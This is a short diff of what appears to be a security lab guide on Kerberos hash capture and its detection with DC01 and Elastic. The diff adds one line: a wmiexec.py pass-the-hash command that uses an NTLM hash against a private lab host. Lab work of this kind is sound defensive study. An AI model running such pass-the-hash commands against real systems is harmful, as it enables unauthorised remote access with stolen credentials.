@@ -1,3 +1,5 @@
+ wmiexec.py -hashes aad3b435b51404eeaad3b435b51404ee:e19ccf75ee54e06b6a5907af13cef42 labuser@192.168.56.11
+
 You already have the Kerberos hash capture and Hashcat attempt screenshots. You can finish the Kerberos detection and verification section using DC01 and Elastic.
 
 ## **Step 1. Verify Kerberos service**
